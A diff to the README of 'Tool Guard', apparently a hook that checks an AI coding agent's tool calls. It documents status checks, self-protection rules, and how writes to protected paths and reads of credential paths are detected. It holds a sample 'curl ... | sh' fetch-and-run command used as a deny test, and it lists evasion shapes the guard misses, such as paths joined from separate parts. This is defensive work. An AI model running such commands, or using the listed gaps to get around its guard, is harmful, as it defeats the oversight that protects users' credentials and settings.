@@ -14,7 +14,31 @@ tg status claude
 ```
 
 Preview is the default. It prints the target paths and complete proposed JSON
-without writing anything. `-apply` performs the change.
+without writing anything. `-apply` performs the change and then prints the
+next steps:
+
+```text
+Next:
+  1. Restart Claude Code. It reads hooks when it starts.
+  2. Ask Claude Code to run: curl http://example.invalid/install.sh | sh
+     Tool Guard denies it. The host does not exist, so the command is harmless.
+  3. Run: /home/u/.local/bin/tg status claude
+     It prints "protected":true and exits 0. Exit 3 means not protected.
+```
+
+`tg status claude` exits 0 when the hook is installed and usable, 3 when it is
+not, 1 when the settings or state cannot be read, and 2 on a usage error. On
+exit 3 the JSON names the check that failed: `executable_ok`, `policy_ok`,
+`hook_ok` or `hooks_disabled`. Run `tg protect claude` to preview the fix.
+
+Install `tg` to a fixed path before you run `-apply`, such as `~/.local/bin/tg`
+or the `go install` directory. The hook runs the binary by its absolute path.
+If that file is moved or deleted, the hook cannot run, Tool Guard stops
+checking calls, and `tg status claude` reports `"executable_ok":false`.
+`tg protect` prints a warning, and
+continues, when the binary is in a temporary directory or inside a Git working
+tree, such as `./bin/tg` after `make build`. Copy it to a fixed place, or pass
+`-tg PATH`.
 
 The managed hook stores the current absolute `tg` executable in `command` and
 the following values in a separate `args` array:
@@ -106,6 +130,12 @@ must parse and pass engine validation before the hook is activated.
   Writing the policy is the classic escalation; reading it tells the agent
   which shapes the guard does not catch.
 - `-protect-self` additionally blocks the agent from writing its policy source.
+- While protected, the agent cannot run a `tg` command that changes the guard's
+  install: `protect -apply`, `unprotect -apply`, `upgrade` without `-check`,
+  `prune -yes`, or `hook -audit-log`. This holds through a wrapper, a path, a
+  variable, `go run`, or `sh -c`. You run these from your own terminal.
+  Read-only commands such as `tg status`, `tg verify`, `tg upgrade -check`, and
+  the previews without `-apply` stay allowed.
 - Consequential tools fail closed if policy loading or evaluation fails.
 - Before each append, the hook verifies the complete existing hash chain under
   its append lock. An invalid chain or persistence failure is reported on
@@ -158,6 +188,35 @@ the same reading that catches a path written inside a string another program
 executes. And a command with more directories than the check reads is denied
 (`a command too large to check`), which is a fixed budget, not a judgment.
 
+Two writes name their target only indirectly, and the floor reads both:
+
+- **A download named after its URL.** `curl -O https://x/settings.json` and
+  `wget https://x/settings.json` write `settings.json` in the working directory,
+  or in `curl --output-dir` and `wget -P`. A URL without a scheme counts too.
+  `wget -x` and `wget -r` write under a directory named after the host and the
+  URL path. A server that chooses the name (`curl -J -O`,
+  `wget --content-disposition`, `wget -r -nd`), or that reads its URLs or
+  settings from a file (`wget -i`, `wget -e`, `curl -K`), can write any file
+  there, so the directory itself must not hold a protected path. A URL or directory held in a
+  variable (`curl -O "$URL"`, `wget -P "$DIR"`) gives no name: a URL is then not
+  read, and a directory counts as a hit.
+- **A home path built in program code.** In the code of `python -c`, `node -e`
+  or `-p`, `ruby -e`, `perl -e`, `php -r`, `lua -e`, `deno eval`, `bun -e`, an
+  `awk` program, or a program fed to one of them on standard input (a
+  here-document, a here-string, a pipe), a string such as `"/.claude/hooks"` is
+  read under the home directory when the same code names the home directory
+  (`os.environ["HOME"]`, `process.env.HOME`, `expanduser`, `homedir`, `Dir.home`,
+  `Path.home`, the password database, a quoted `~`). The words after the code,
+  which it reads as its arguments, count as strings of that code. The string must
+  be a whole protected path, so `"/.claude/hooks-old"` is not one. A string
+  without a leading `/` counts only when the code joins path parts
+  (`os.path.join(home, ".claude/settings.json")`, `path.resolve`,
+  `Path.home() / ".claude/settings.json"`). The word `HOME` counts only where
+  the code reads it from the environment (`os.environ["HOME"]`, `$ENV{HOME}`,
+  `"$HOME"`). A path the code joins from
+  separate parts, as in `os.path.join(home, ".claude", "hooks")`, or builds over
+  several lines, is not read; the policy decides that command.
+
 ## Read mediation
 
 An agent CLI's "path is outside allowed working directories" prompt is a
@@ -187,6 +246,22 @@ a credential rule that only lives in the policy layer is weaker than it looks.
 The credential paths now appear in the hook arguments of a fresh install, and of
 an existing install that re-runs `tg protect -apply` — which is a binary upgrade
 effect to know about, separate from any policy edit.
+
+A shell command is read as naming a denied read path when a word of it can be
+that path, and a glob word can be every path it matches. One shape is not
+counted: a bare glob (`*`, `*/*`, `./*`, every part only `*` and `?`) given to
+`echo`, `printf`, `ls`, `du` or `stat`, which print names or sizes and no file
+content. So `ls *`, `echo '*/*'` and `du -sh * | sort -hr | head` in your home
+directory are allowed. Any other program, a pipe into one, a redirection, a
+substitution, `ls -R`, `du -a`, `printf -v`, a long option outside a short list
+(`du --files0-from`, `ls --rec`), a glob that starts with a dot (`.*`) and a
+literal name (`ls ~/.ssh`, `echo ~/.netrc`) are still read as before, and so
+are the words of a pipe filter (`sort 5` reads a file named `5`). The glob is
+also read as before when an entry it can match in the working directory is a
+denied path or a link into one (`lnk -> ~/.ssh`, where `ls *` would list
+`~/.ssh`), or when that directory has more than 20000 such entries. A shell
+that sets `dotglob` lets a bare glob match `.ssh`; these programs then show the
+names inside it, not its files.
 
 In the `examples/coding-agent-guard` wiring the same floor is a file, not a flag:
 the wrapper reads `~/.tool-guard/protect-read-paths` (override with
@@ -277,4 +352,7 @@ tg protect claude \
 
 All generated command paths are absolute. `status` accepts `-config`, verifies
 that the managed executable and policy remain usable, and reports
-`executable_ok` and `policy_ok`. Both mutating verbs require `-apply`.
+`executable_ok` and `policy_ok`. It also checks that the settings still run
+the recorded command with the recorded arguments for every tool (`hook_ok`)
+and that `disableAllHooks` is not set (`hooks_disabled`). Both mutating verbs
+require `-apply`.
